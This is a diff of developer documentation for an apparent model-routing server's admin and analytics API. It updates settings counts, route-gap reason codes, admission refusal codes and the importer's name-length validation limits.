-  fired on a field that was already right; without JavaScript it posts all 123 fields and the router
+  fired on a field that was already right; without JavaScript it posts all 124 fields and the router
   still writes only the values that moved. The whitelist is `RUNTIME_SETTINGS` (`settings_runtime.py`):
-  **123 of the 148 settings fields**, and
+  **124 of the 149 settings fields**, and
   `GET /settings` returns exactly that set, so it is also how you tell a runtime-editable key from a
   boot-only one. One of them is `ui_locale` (#353), the interface language this API's **pages** default
   to; it changes nothing about this JSON surface, which stays English, and neither do the docs —
@@ -2958,9 +3051,10 @@ All under `/admin/api/v1/analytics/`; the paths are spelled out below because th
   A route-gap row in `requests` also carries `gap_reason` (#234) — `never_tried`, `route_answered`
   (its last answer on that path was not a gap, so the route came and went), `forgotten_version` (a
   re-derived engine verdict reported a different engine family or version), `forgotten_refresh` (a forced
-  re-probe found the same engine — *Refresh models*, or a tunnel agent reconnecting), `forgotten_reset`
-  or `known` — which says why the router asked that server for a
-  route it does not mount. It is a fact about the router's choice on the viewer's own server, not an
+  re-probe found the same engine — *Refresh models*, or a tunnel agent reconnecting), `forgotten_reset`,
+  `expired` (#925: a `unsupported_error_body` lie's 15-minute memory ran out, while a 404-shaped
+  `unsupported_endpoint` gap stays permanent) or `known` — which says why the router asked that server
+  for a route it does not mount. It is a fact about the router's choice on the viewer's own server, not an
   identity, so it stays visible on a masked row. Null means the attempt is not a route gap, or the row
   predates #234. A candidate whose gap was already remembered is skipped before dispatch and logs no
   row at all (#233).
@@ -2969,7 +3063,10 @@ All under `/admin/api/v1/analytics/`; the paths are spelled out below because th
   id — `capability(flags)` (#64), `route(source)` (#327/#330, where `source` is `origin-answer` for the
   engine's own verdict or `known-by-version` for the shipped support matrix), `gap_memory` (#233),
   `load_failed` (#312), `swap_cooldown` (#333), `availability` (#99), `protocol` (#192),
-  `not_advertised`, `offline` (#32/#33), `owner_parked` (#292), `not_shared`, `queue_full` (#314),
+  `not_advertised`, `offline` (#32/#33 — #938: a machine the operator switched off writes
+  `offline(disabled)`, the same code with the gate in parentheses, because a bare `offline` beside a row
+  whose `status` reads `online` was read as a lost tunnel on #934), `owner_parked` (#292), `not_shared`,
+  `queue_full` (#314),
   `warming` (#103), `queue_timeout`, `server_offline` and `client_cancelled` (#169/#322). Pairs are
   ordered and deduplicated so an identical admission writes an identical string — that is what lets a
   storm of thousands of refusals group into one Analytics row instead of thousands of near-identical
@@ -3674,12 +3771,12 @@ operator token gets 403 on it over MCP exactly as over REST, and the scoped pair
   - **a text field longer than the typed door's bound is refused too** (#788): `servers[].name`,
     `servers[].display_name` and `virtual_profiles[].name`. `POST /servers` refuses either server
     field over 120 characters (`Field(max_length=120)` on `ServerCreate`) and
-    `POST /admin/api/v1/virtual` refuses a pool name over 80; the importer ran the slug rule (#207)
+    `POST /admin/api/v1/virtual` refuses a pool name over 120 (#1014); the importer ran the slug rule (#207)
     and the SSRF rule (§11) by hand and read the length with `str()`, so `{"name": "x…300"}` answered
     `200` and stored a 300-character slug — and `name` is the first half of every public model id,
     which rides the model listing, the request log and every card on the Servers page. Each bound is
     read off the schema the other door validates against rather than repeated in the importer, so the
-    two doors cannot drift and the two different numbers stay two facts; the refusal reads
+    two doors cannot drift; the refusal reads
     `` `name` in `servers` entry 'gpu1' is "xxx…", not at most 120 characters``, and the seed skips
     that entry. #298 closed the same divergence for the capability overlay's size cap, #756 for the
     web forms. One deliberate difference remains: the importer trims a name (`"  box  "` and `"box"`
